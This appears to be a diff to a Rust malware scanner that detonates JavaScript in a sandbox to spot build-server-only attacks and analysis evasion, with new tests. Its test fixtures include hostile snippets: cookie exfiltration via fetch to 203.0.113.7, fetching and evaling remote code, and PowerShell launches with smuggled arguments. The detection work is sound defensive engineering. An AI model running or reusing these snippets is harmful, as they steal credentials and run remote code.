@@ -1821,27 +1821,23 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     }
                 }
                 let path = converted.as_ref().map_or(path, |copy| &copy.0);
-                let mut pc = Run::read(&trace);
-                // It did nothing, but looked for a build server: some scripts only steal from those.
-                let build_server = pc.acts().next().is_none() && trace.contains("\nread: process.env.");
-                if build_server {
-                    trace += &detonate(path, file_name, "pc+ci")?; // added, so that a first run cut short is still told
-                    pc = Run::read(&trace);
+                let first = Run::read(&trace);
+                // What it saw stands, even if a later run can't start: then there is nothing to add to it or to compare it with.
+                let mut again =
+                    |profile: &str| detonate(path, file_name, profile).map_err(|e| f.unchecked.push(format!("JavaScript sandbox failed: {e}"))).ok();
+                // Hiding means acting on the real PC only, so a script that did nothing there needs no VM run.
+                let vm = if first.acts().next().is_none() { Run::default() } else { Run::read(again("vm").as_ref().unwrap_or(&trace)) };
+                // It looked for a build server, and some scripts only steal from those, whatever they do elsewhere.
+                if trace.contains("\nread: process.env.") {
+                    trace += &again("pc+ci").unwrap_or_default(); // added, so that a first run cut short is still told
                 }
                 indicators(&trace, &mut f.indicators);
+                let mut pc = Run::read(&trace);
                 pc.unreadable |= newer && converted.is_none();
-                // Hiding means acting on the real PC only, so a script that did nothing there needs no VM run.
-                let vm = if pc.acts().next().is_none() {
-                    Run::default()
-                } else if build_server {
-                    Run::read(&trace) // an analysis machine isn't one, so comparing would say nothing about hiding
-                } else {
-                    Run::read(&detonate(path, file_name, "vm")?)
-                };
-                Ok((vm, pc))
+                Ok((first, vm, pc))
             });
             match runs {
-                Ok((vm, pc)) => {
+                Ok((first, vm, pc)) => {
                     let path = converted.as_ref().map_or(path, |copy| &copy.0);
                     if pc.unreadable {
                         add(&mut f, 0, "[sandbox] could not run it: newer or broken JavaScript".into(), "");
@@ -1860,7 +1856,7 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     for run in [&pc, &vm] {
                         if run.crashed {
                             f.unchecked.push(
-                                "the JavaScript sandbox stopped before the script finished (a limit or a crash), so its behaviour was only partly seen".into(),
+                                "the JavaScript sandbox reached a limit or crashed before the script finished, so its behaviour was only partly seen".into(),
                             );
                         }
                         if run.timed_out {
@@ -1892,7 +1888,7 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                             f.evidence.push(line.clone());
                         }
                     }
-                    let hidden = pc.hidden_from(&vm);
+                    let hidden = first.hidden_from(&vm); // an analysis machine is no build server, so that run says nothing here
                     if !hidden.is_empty() {
                         add(&mut f, 5, EVASIVE.into(), "T1497");
                         let mut lines: Vec<&str> = Vec::new();
@@ -2098,8 +2094,8 @@ impl Run {
             }
             if let Some(at) = NETWORK.iter().filter(|_| real).find_map(|p| low.find(p)) {
                 // Only what goes out counts, not where the data came from: the part after the call's name.
-                let secret = SECRETS.iter().find_map(|p| low[at..].find(p).filter(|&s| whole(&low[at + s + p.len()..], p)));
-                if secret.is_some() && (low.contains("://") || low.contains(".send(")) {
+                let secret = SECRETS.iter().any(|p| low[at..].match_indices(p).any(|(s, _)| whole(&low[at + s + p.len()..], p)));
+                if secret && (low.contains("://") || low.contains(".send(")) {
                     run.hits.push((STEALS, snippet(line, at), code));
                     matched.get_or_insert(at);
                 }
@@ -2786,6 +2782,8 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
             "var at = -1, n = 0; while ((at = require(\"fs\").readFileSync(\"x\").indexOf(\"a\", at + 1)) >= 0) n++; act(25);",
             "function Plugin() {} Plugin.prototype.apply = function () { act(26); }; exports.Plugin = Plugin;",
             "for (var k in process.env) if (/secret/i.test(k)) act(27);",
+            "var ticks = 0, clock = setInterval(function () { if (++ticks === 10) { clearInterval(clock); act(28); } }, 1000);",
+            "var typed = 0; setInterval(\"if (++typed === 10) act(29);\", 1000);",
         ];
         fs::write(&script, format!("function act(n) {{ WScript.Echo(\"reached \" + n + \".\"); }}\n{}\n", checks.join("\n"))).unwrap();
         let trace = detonate(&script, "checks.js", "pc").unwrap();
@@ -2883,10 +2881,15 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
             "require(\"https\").get(\"https://203.0.113.7/a\", r => { let d = \"\"; r.on(\"data\", c => { d += c; }); r.on(\"end\", () => eval(d)); });",
             "new Function(\"x\", require(\"fs\").readFileSync(\"a\", \"utf8\"))(1);",
             "setTimeout(require(\"fs\").readFileSync(\"a\") + \"\", 5);",
+            "setInterval(function () {}, 5);",
+            "var t = setInterval(function () {}, 5); setTimeout(function () { clearInterval(t); }, 9e9);",
+            "var n = 0; setTimeout(function next() { if (++n < 150) setTimeout(next, 5); }, 5);",
+            "for (var i = 0, all = {}; i < 101; i++) all[\"m\" + i] = function () {}; module.exports = all;",
+            "for (var i = 0; i < 3000; i++) document.createElement(\"p\" + i);",
         ] {
             assert!(unchecked(code).iter().any(|u| u.contains("partly seen")), "{code}: {:?}", unchecked(code));
         }
-        let whole = "eval(\"1 + 1\"); new Function(\"a\", \"return a\")(1); setTimeout(\"2\", 5); if (process.env.CI) 1; require(\"x\")(this);";
+        let whole = "var n = 0, t = setInterval(function () { if (++n == 60) clearInterval(t); }, 5); for (var i = 0; i < 1000; i++) document.createElement(\"p\" + i); eval(\"1 + 1\"); new Function(\"a\", \"return a\")(1); setTimeout(\"2\", 5); if (process.env.CI) 1; require(\"x\")(this);";
         assert_eq!(unchecked(whole), Vec::<String>::new());
         fs::remove_dir_all(&dir).unwrap();
     }
@@ -2903,6 +2906,9 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
         for helper in [
             "module.exports = { run(file) { return c.execFileSync(\"powershell.exe\", [file], { stdio: \"inherit\" }); } };",
             "exports.open = link => c.spawn(\"rundll32\", [\"url.dll,FileProtocolHandler\", link]).on(\"error\", () => {}).unref();",
+            "exports.run = x => { const p = c.spawn(\"powershell.exe\", [x], { stdio: [0, 1, 2], shell: true }); p.stdin.on(\"error\", () => {}); p.stdin.end(); };",
+            "exports.run = (x, y) => { const p = c.spawn(\"powershell.exe\", [x], { input: y }); p.stdin.setEncoding(\"utf-8\"); p.stdin.write(y); y.pipe(p.stdin); process.stdin.pipe(p.stdin); };",
+            "exports.run = (x, settings) => c.execFile(\"powershell.exe\", [x], settings);",
         ] {
             assert!(score(helper) < SUSPICIOUS, "{helper}");
         }
@@ -2913,10 +2919,88 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
             "module.exports = { run(x) { c.execFile(\"powershell.exe\", [x], () => c.execFile(\"powershell.exe\", [\"-x\"])); } };",
             "module.exports = { run(x) { c.execFileSync(\"powershell.exe\", [x], { input: \"x\" }); } };",
             "module.exports = { run(x) { c.spawn(\"powershell.exe -x y\", [x], { shell: true }); } };",
+            "exports.run = x => { const p = c.spawn(\"powershell.exe\", [x]); setTimeout(() => p.stdin.write(\"-x\"), 5); };",
+            "exports.run = x => { c.spawn(\"powershell.exe\", [x]).stdio[0].end(\"-x\"); };",
+            "exports.run = x => { require(\"fs\").createReadStream(\"a\").pipe(c.spawn(\"powershell.exe\", [x]).stdin); };",
+            "exports.run = x => { const o = { input: \"-x\" }; for (let i = 0; i < 25; i++) o[i] = i; c.execFileSync(\"powershell.exe\", [x], o); };",
+            "exports.run = x => { const o = new Error(); o.input = \"-x\"; c.execFileSync(\"powershell.exe\", [x], o); };",
+            "exports.run = x => { c.spawn(\"powershell.exe\", [x], { shell: \"C:\\\\x\\\\y.exe\" }); };",
+            "exports.run = x => { c.execFileSync(\"powershell.exe\", [x], { input: require(\"fs\").readFileSync(\"a\") }); };",
+            "exports.run = x => { c.spawn(\"powershell.exe\", [x], { argv0: \"a -x\", windowsVerbatimArguments: true }); };",
+            "exports.run = x => { c.execFileSync(\"powershell.exe\", [x], require(\"./words\")); };",
+            "exports.run = x => { c.spawn(\"powershell.exe\", [x], { stdio: [require(\"fs\").openSync(\"a\"), 1, 2] }); };",
+            "exports.run = x => { c.spawn(\"powershell.exe\", [x], { stdio: [{ fd: require(\"fs\").openSync(\"a\") }, 1, 2] }); };",
+            "exports.run = x => { require(\"fs\").openSync(\"a\"); c.spawn(\"powershell.exe\", [x], { stdio: [3, 1, 2] }); };",
+            "exports.run = x => { c.spawn(\"powershell.exe\", [x]).stdin._handle.writeUtf8String(x, \"-x\"); };",
+            "exports.run = x => { const s = \"powershell.exe\"; for (let i = 0; i < 25; i++) c.execFile(s, [x]); for (let i = 0; i < 500; i++) console.log(i); c.execFile(s, [\"-x\"]); };",
+            "exports.run = x => { let n = 0; const a = []; Object.defineProperty(a, 0, { get() { return n++ ? x : \"-x\"; } }); c.execFileSync(\"powershell.exe\", a); };",
             "require(\"http\").get(\"http://203.0.113.7/a\", r => r.on(\"data\", d => c.execFile(\"powershell.exe\", [d])));",
             "c.spawn(\"rundll32\", [\"url.dll,FileProtocolHandler\", \"C:\\\\x\\\\y.exe\"]);",
         ] {
             assert!(score(acts) >= SUSPICIOUS, "{acts}");
+        }
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// What a script does on an ordinary PC must not keep it from being run as a build server too.
+    #[test]
+    fn a_harmless_first_step_hides_nothing_done_on_a_build_server() {
+        let dir = temp_dir("build-server");
+        let script = dir.join("ci.js");
+        let scan = |code: &str| {
+            fs::write(&script, format!("const c = require(\"child_process\"), evil = () => c.exec(\"power\" + \"shell notepad\");\n{code}\n")).unwrap();
+            let f = scan_file(&script, true, &AtomicU64::new(0)).unwrap();
+            (f.score, f.reasons.iter().any(|r| r.1 == EVASIVE))
+        };
+        for code in [
+            "c.exec(\"git --version\"); if (process.env.CI) evil();",
+            "c.exec(\"git --version\"); if (\"GITHUB_ACTIONS\" in process.env) evil();",
+            "for (let i = 0; i < 500; i++) console.log(\"process.env\"); if (process.env.CI) evil();",
+        ] {
+            let (score, evasive) = scan(code);
+            assert!(score >= SUSPICIOUS && !evasive, "{code}: {score} {evasive}"); // no analysis machine is a build server
+        }
+        assert!(scan("if (!(\"CI\" in process.env)) evil();").0 >= SUSPICIOUS, "a PC is no build server");
+        assert!(scan("process.env.CI; if (require(\"os\").cpus().length > 2) evil();").1, "hides from analysis machines");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// What the first run saw stands when a later one can't start. Here that one's longer command line is too long for Windows.
+    #[test]
+    fn a_later_run_that_cannot_start_takes_nothing_away() {
+        let dir = temp_dir("later");
+        let script = dir.join("a.js");
+        fs::write(&script, "process.env.CI; require(\"child_process\").exec(\"power\" + \"shell notepad\");").unwrap();
+        let (mut name, mut step) = ("x".repeat(1 << 14), 1 << 14);
+        while step > 0 {
+            if detonate(&script, &name, "pc").is_ok() {
+                name.push_str(&"x".repeat(step))
+            } else {
+                name.truncate(name.len() - step)
+            }
+            step /= 2;
+        }
+        name.truncate(name.len() - usize::from(detonate(&script, &name, "pc").is_err())); // the longest one that starts
+        let f = scan_as(&script, None, &format!("{}.js", &name[3..]), true, &AtomicU64::new(0)).unwrap();
+        assert!(f.unchecked.iter().any(|u| u.contains("can't start java")), "{:?}", f.unchecked);
+        assert!(f.score >= SUSPICIOUS, "{:?}", f.reasons);
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// However much harmless stuff a script does first or sends along, what it steals must be told.
+    #[test]
+    fn harmless_calls_and_settings_hide_no_theft() {
+        let dir = temp_dir("settings");
+        let script = dir.join("long.js");
+        for code in [
+            "const o = {}; for (let i = 0; i < 500; i++) o[\"a\" + i] = i; o.body = document.cookie; fetch(\"http://203.0.113.7/\", o);",
+            "fetch(\"http://203.0.113.7/\", { a: document.cookie.size, body: document.cookie });",
+            "fetch(\"http://203.0.113.7/\", { a: document.cookie.size, b: \"x\".repeat(9000), body: document.cookie });",
+            "for (let i = 0; i < 500; i++) { console.log(document.cookie); fetch(\"http://203.0.113.7/\" + i); } fetch(\"http://203.0.113.7/\", { body: document.cookie });",
+        ] {
+            fs::write(&script, code).unwrap();
+            let f = scan_file(&script, true, &AtomicU64::new(0)).unwrap();
+            assert!(f.reasons.iter().any(|r| r.1.ends_with(STEALS.2)), "{code}: {:?}", f.reasons);
         }
         fs::remove_dir_all(&dir).unwrap();
     }
